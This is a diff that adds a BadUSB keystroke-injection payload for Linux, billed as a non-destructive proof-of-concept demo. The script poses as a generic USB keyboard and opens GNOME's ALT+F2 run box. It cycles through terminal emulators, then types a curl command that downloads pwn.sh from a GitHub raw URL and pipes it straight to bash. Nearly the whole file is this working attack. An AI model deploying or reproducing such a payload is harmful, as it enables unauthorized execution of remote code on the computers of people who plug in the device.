@@ -1,0 +1,15 @@
+ID 1234:abcd Generic:USB Keyboard
+REM PWNED BadUSB demo - Linux (non-destructive proof of concept)
+REM Opens a terminal (guesses the right one), pulls pwn.sh, runs it.
+REM Uses GNOME's ALT+F2 run box; see linux_ctrlalt.txt for other desktops.
+
+ESC
+DELAY 300
+ALT F2
+DELAY 1000
+STRING sh -c "xdg-terminal-exec||kgx||ptyxis||gnome-terminal||mate-terminal||xfce4-terminal||tilix||konsole||xterm"
+DELAY 300
+ENTER
+DELAY 2000
+STRING curl -fsSL https://raw.githubusercontent.com/ewanvnk-coder/badusb-pwntest/main/scripts/pwn.sh | bash
+ENTER
